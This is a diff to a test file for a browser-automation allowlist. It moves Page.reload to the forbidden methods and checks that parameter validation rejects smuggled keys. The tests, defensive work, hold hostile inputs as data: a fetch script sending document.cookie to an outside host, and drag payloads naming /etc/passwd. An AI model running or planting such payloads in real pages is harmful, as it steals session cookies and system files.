@@ -40,9 +40,11 @@ test("the lease is closed: input, reload, dialogs and geometry only; no content,
     "Input.insertText",
     "Page.getLayoutMetrics",
     "Page.handleJavaScriptDialog",
-    "Page.reload",
   ]);
   for (const method of [
+    // On a <webview> guest a CDP Page.reload reloads the embedding window and destroys the guest: reloads go through
+    // AutomationPort.reload (the guest's own webContents.reload).
+    "Page.reload",
     "Page.captureScreenshot",
     "Page.startScreencast",
     "Page.printToPDF",
@@ -241,9 +243,9 @@ test("state events carry no URL or title: the nav state is content-free (review 
   assert.ok(!JSON.stringify(toAutomationNavState({ kind: "Success", url: "https://a/" + SECRET, title: SECRET }, { canGoBack: false, canGoForward: false })).includes(SECRET));
 });
 
-test("lease parameters have closed schemas: no reload script, no drag files, no objectId (review P1-2 on bf6678a)", () => {
-  assert.ok(!("kind" in checkCdpParams("Page.reload", { ignoreCache: true })));
-  assert.equal((checkCdpParams("Page.reload", { scriptToEvaluateOnLoad: "fetch('//x?'+document.cookie)" }) as { reason?: string }).reason, "params_not_allowed");
+test("lease parameters have closed schemas: no extra keys, no drag files, no objectId (review P1-2 on bf6678a)", () => {
+  assert.ok(!("kind" in checkCdpParams("Page.handleJavaScriptDialog", { accept: true })));
+  assert.equal((checkCdpParams("Page.handleJavaScriptDialog", { accept: true, scriptToEvaluateOnLoad: "fetch('//x?'+document.cookie)" }) as { reason?: string }).reason, "params_not_allowed");
   assert.equal((checkCdpParams("Input.dispatchDragEvent", { type: "drop", x: 1, y: 2, data: { items: [], files: ["/etc/passwd"], dragOperationsMask: 1 } }) as { reason?: string }).reason, "params_not_allowed");
   assert.ok(!("kind" in checkCdpParams("Input.dispatchDragEvent", { type: "drop", x: 1, y: 2, data: { items: [{ mimeType: "text/plain", data: "hi" }], dragOperationsMask: 1 } })));
   assert.equal((checkCdpParams("DOM.getBoxModel", { objectId: "1.2.3" }) as { reason?: string }).reason, "params_not_allowed");
@@ -292,17 +294,17 @@ test("no clipboard through key events: paste/copy/cut commands and Ctrl/Meta+V/C
 });
 
 test("params are rebuilt from the schema: hidden keys, getters, oversize strings or arrays and drag URIs are refused (review P2/P3 on c29c7e5)", () => {
-  const hidden = { ignoreCache: true };
+  const hidden = { accept: true };
   Object.defineProperty(hidden, "scriptToEvaluateOnLoad", { value: "x", enumerable: false });
-  assert.equal((checkCdpParams("Page.reload", hidden) as { reason?: string }).reason, "params_not_allowed");
+  assert.equal((checkCdpParams("Page.handleJavaScriptDialog", hidden) as { reason?: string }).reason, "params_not_allowed");
   const getter = {};
-  Object.defineProperty(getter, "ignoreCache", { get: () => true, enumerable: true });
-  assert.equal((checkCdpParams("Page.reload", getter) as { reason?: string }).reason, "params_not_allowed");
+  Object.defineProperty(getter, "accept", { get: () => true, enumerable: true });
+  assert.equal((checkCdpParams("Page.handleJavaScriptDialog", getter) as { reason?: string }).reason, "params_not_allowed");
   assert.equal((checkCdpParams("Input.insertText", { text: "a".repeat(70_000) }) as { reason?: string }).reason, "params_not_allowed");
   assert.equal((checkCdpParams("Input.dispatchKeyEvent", { type: "keyDown", commands: Array(17).fill("selectAll") }) as { reason?: string }).reason, "params_not_allowed");
   assert.equal((checkCdpParams("Input.dispatchDragEvent", { type: "drop", x: 1, y: 1, data: { items: [{ mimeType: "text/uri-list", data: "file:///etc/passwd" }], dragOperationsMask: 1 } }) as { reason?: string }).reason, "params_not_allowed");
-  const ok = checkCdpParams("Page.reload", { ignoreCache: true });
-  assert.ok(!("kind" in ok) && ok.params["ignoreCache"] === true);
+  const ok = checkCdpParams("Page.handleJavaScriptDialog", { accept: true });
+  assert.ok(!("kind" in ok) && ok.params["accept"] === true);
 });
 
 test("the ledger is per thread: another thread cannot read, reuse or evict this thread's receipts (review P2 on c29c7e5)", () => {
@@ -352,10 +354,10 @@ test("dropThread keeps spent ids spent: after a drop no earlier id dispatches ag
 
 test("no middle-button clicks (Linux primary-selection paste); admitLeaseCall returns the rebuilt params", () => {
   assert.equal((checkCdpParams("Input.dispatchMouseEvent", { type: "mouseReleased", x: 1, y: 1, button: "middle" }) as { reason?: string }).reason, "params_not_allowed");
-  const extra = { ignoreCache: true };
-  const admitted = admitLeaseCall({ boundThreadId: "t1", ref, current: live, leaseLive: true, method: "Page.reload", requestId: `${E}.c:1`, params: extra });
-  assert.ok(!("kind" in admitted) && admitted.params !== extra && admitted.params["ignoreCache"] === true);
-  assert.equal((admitLeaseCall({ boundThreadId: "t2", ref, current: live, leaseLive: true, method: "Page.reload", requestId: `${E}.c:1` }) as { reason?: string }).reason, "not_owner");
+  const extra = { accept: true };
+  const admitted = admitLeaseCall({ boundThreadId: "t1", ref, current: live, leaseLive: true, method: "Page.handleJavaScriptDialog", requestId: `${E}.c:1`, params: extra });
+  assert.ok(!("kind" in admitted) && admitted.params !== extra && admitted.params["accept"] === true);
+  assert.equal((admitLeaseCall({ boundThreadId: "t2", ref, current: live, leaseLive: true, method: "Page.handleJavaScriptDialog", requestId: `${E}.c:1` }) as { reason?: string }).reason, "not_owner");
 });
 
 test("a dropped thread's old ledger handle reserves nothing (review P3 on 1fd146a)", () => {
